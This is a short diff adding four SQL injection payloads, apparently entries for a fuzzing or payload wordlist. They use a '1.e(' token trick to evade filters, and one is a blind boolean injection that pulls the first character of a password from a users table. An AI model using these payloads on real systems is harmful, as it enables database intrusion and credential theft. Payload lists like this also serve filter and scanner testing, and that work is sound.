@@ -1,0 +1,4 @@
+' or 1.e(")='
+1.e(ascii
+1.e(substring(
+1.e(ascii 1.e(substring(1.e(select password from users limit 1 1.e,1 1.e) 1.e,1 1.e,1 1.e)1.e)1.e) = 70 or'1'='2
